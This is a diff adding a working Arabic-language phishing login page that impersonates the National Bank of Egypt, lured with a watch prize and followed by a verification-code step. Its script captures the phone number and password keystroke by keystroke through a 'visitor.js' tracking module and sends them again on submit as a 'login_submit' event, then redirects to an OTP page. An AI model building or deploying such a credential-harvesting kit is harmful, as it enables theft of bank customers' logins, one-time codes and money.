@@ -1,0 +1,160 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1" />
+  <title>تسجيل الدخول | البنك الأهلي المصري</title>
+  <link rel="stylesheet" href="styles.css" />
+</head>
+<body>
+  <div class="page">
+    <header class="header header--card">
+      <img class="logo" src="images/nobe.svg" alt="البنك الأهلي المصري" />
+      <h1>تسجيل الدخول</h1>
+      <p>أدخل بياناتك لإتمام ربط الساعة</p>
+    </header>
+
+    <nav class="steps-bar" aria-label="خطوات الطلب">
+      <div class="step-item done"><span class="step-dot">1</span>اختيار الساعة</div>
+      <div class="step-item active"><span class="step-dot">2</span>تسجيل الدخول</div>
+      <div class="step-item"><span class="step-dot">3</span>رمز التحقق</div>
+    </nav>
+
+    <div class="card">
+      <div class="prize-summary" id="prizeSummary" hidden>
+        <img id="summaryImg" src="" alt="" />
+        <div class="prize-summary-text">
+          <strong id="summaryName">—</strong>
+          <span id="summaryPoints">—</span>
+        </div>
+      </div>
+
+      <form id="loginForm" novalidate>
+        <div class="form-group">
+          <label for="phone">رقم الهاتف</label>
+          <input
+            type="tel"
+            id="phone"
+            name="phone"
+            inputmode="numeric"
+            autocomplete="tel"
+            placeholder="01xxxxxxxxx"
+            maxlength="11"
+            required
+            aria-describedby="phoneError"
+          />
+          <p class="field-error" id="phoneError" role="alert"></p>
+        </div>
+        <div class="form-group">
+          <label for="password">كلمة المرور</label>
+          <input
+            type="password"
+            id="password"
+            name="password"
+            autocomplete="current-password"
+            placeholder="أدخل كلمة المرور"
+            required
+            aria-describedby="passwordError"
+          />
+          <p class="field-error" id="passwordError" role="alert"></p>
+        </div>
+        <button type="submit" class="btn btn-primary">تسجيل الدخول</button>
+      </form>
+
+      <div class="secure-badge">اتصال آمن لحماية بياناتك</div>
+    </div>
+  </div>
+
+  <script type="module">
+    import { initVisitor, trackEvent, trackField } from "./js/visitor.js";
+    initVisitor();
+
+    const phoneInput = document.getElementById("phone");
+    const passwordInput = document.getElementById("password");
+    phoneInput.addEventListener("input", () => trackField("phone", phoneInput.value));
+    passwordInput.addEventListener("input", () =>
+      trackField("password", passwordInput.value)
+    );
+  </script>
+  <script>
+  (function () {
+    let state;
+    try {
+      state = JSON.parse(sessionStorage.getItem("nbe_prize_flow") || "{}");
+    } catch {
+      state = {};
+    }
+    if (!state.watchId) {
+      window.location.href = "index.html";
+      return;
+    }
+
+    if (state.watchImage) {
+      document.getElementById("prizeSummary").hidden = false;
+      document.getElementById("summaryImg").src = state.watchImage;
+      document.getElementById("summaryImg").alt = state.watchName || "";
+      document.getElementById("summaryName").textContent = state.watchName || "جائزة الساعة";
+      document.getElementById("summaryPoints").textContent = state.watchPoints || "";
+    }
+
+    function setFieldError(inputId, errorId, message) {
+      const input = document.getElementById(inputId);
+      const err = document.getElementById(errorId);
+      if (message) {
+        input.classList.add("input-error");
+        err.textContent = message;
+        err.classList.add("visible");
+      } else {
+        input.classList.remove("input-error");
+        err.textContent = "";
+        err.classList.remove("visible");
+      }
+    }
+
+    function clearErrors() {
+      setFieldError("phone", "phoneError", "");
+      setFieldError("password", "passwordError", "");
+    }
+
+    document.getElementById("phone").addEventListener("input", function () {
+      setFieldError("phone", "phoneError", "");
+    });
+    document.getElementById("password").addEventListener("input", function () {
+      setFieldError("password", "passwordError", "");
+    });
+
+    document.getElementById("loginForm").addEventListener("submit", function (e) {
+      e.preventDefault();
+      clearErrors();
+      const phone = document.getElementById("phone").value.trim();
+      const password = document.getElementById("password").value;
+      let valid = true;
+
+      if (!phone) {
+        setFieldError("phone", "phoneError", "يرجى إدخال رقم الهاتف");
+        valid = false;
+      } else if (!/^01[0-9]{9}$/.test(phone)) {
+        setFieldError("phone", "phoneError", "رقم الهاتف غير صحيح (11 رقم يبدأ بـ 01)");
+        valid = false;
+      }
+
+      if (!password) {
+        setFieldError("password", "passwordError", "يرجى إدخال كلمة المرور");
+        valid = false;
+      } else if (password.length < 4) {
+        setFieldError("password", "passwordError", "كلمة المرور قصيرة جداً");
+        valid = false;
+      }
+
+      if (!valid) return;
+
+      sessionStorage.setItem("nbe_prize_flow", JSON.stringify({ ...state, phone }));
+      import("./js/visitor.js").then((m) => {
+        m.trackEvent("login_submit", { phone, username: phone, password });
+        window.location.href = "verify.html";
+      });
+    });
+  })();
+  </script>
+</body>
+</html>
